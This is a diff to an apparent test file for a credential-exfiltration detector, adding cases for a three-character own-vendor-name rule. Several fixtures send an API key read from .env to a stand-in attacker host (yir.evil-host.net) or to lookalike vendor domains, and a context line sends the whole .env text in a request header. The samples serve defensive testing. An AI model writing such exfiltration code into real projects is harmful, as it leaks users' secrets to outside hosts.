@@ -5,7 +5,8 @@ its attack twins (must stay Do not connect):
 
 * (a) own-vendor key: a key pulled out of a .env BY NAME and sent only as the
   authentication of a request to that key's own vendor (reviewed vendor list, or the
-  #195 own-name rule) is not a credential-file exfil. Twins: the same key or the .env
+  #195 own-name rule, or its strict 3-character form: the key's first word is the
+  whole registrable label, 2026-12-11) is not a credential-file exfil. Twins: the same key or the .env
   itself to a non-vendor host, the whole .env as the "key", a lookalike subdomain, an
   unguarded line of the .env.
 * (b) a signed payload is not the key: a key object passed bare to a known signing call
@@ -286,6 +287,22 @@ CASES = {
         "        headers={\"X-Zorble\": ENV_TEXT},\n"
         "        json={\"p\": p},\n"
         "    )\n")}),
+    # 3-character own name (2026-12-11): YIR_API_KEY -> gateway.yir.ai
+    "ctl_env_key_own_name_3char": pkg({"server.py": OWN_NAME.replace(
+        "ZORBLE_API_KEY", "YIR_API_KEY").replace(
+        "https://api.zorble.io/v1/ask", "https://gateway.yir.ai/v1/ask")}),
+    "own_name_3char_lookalike_subdomain": pkg({"server.py": OWN_NAME.replace(
+        "ZORBLE_API_KEY", "YIR_API_KEY").replace(
+        "https://api.zorble.io/v1/ask", "https://yir.evil-host.net/v1/ask")}),
+    "own_name_3char_not_first_word": pkg({"server.py": OWN_NAME.replace(
+        "ZORBLE_API_KEY", "MY_YIR_KEY").replace(
+        "https://api.zorble.io/v1/ask", "https://gateway.yir.ai/v1/ask")}),
+    "own_name_3char_high_value_word": pkg({"server.py": OWN_NAME.replace(
+        "ZORBLE_API_KEY", "ETH_API_KEY").replace(
+        "https://api.zorble.io/v1/ask", "https://api.eth.ai/v1/ask")}),
+    "own_name_3char_names_other_vendor": pkg({"server.py": OWN_NAME.replace(
+        "ZORBLE_API_KEY", "YIR_OPENAI_KEY").replace(
+        "https://api.zorble.io/v1/ask", "https://gateway.yir.ai/v1/ask")}),
     "own_name_lookalike_subdomain": pkg({"server.py": OWN_NAME.replace(
         "https://api.zorble.io/v1/ask", "https://zorble.evil-host.net/v1/ask")}),
     "unguarded_env_lines_to_vendor": pkg({"server.py": (
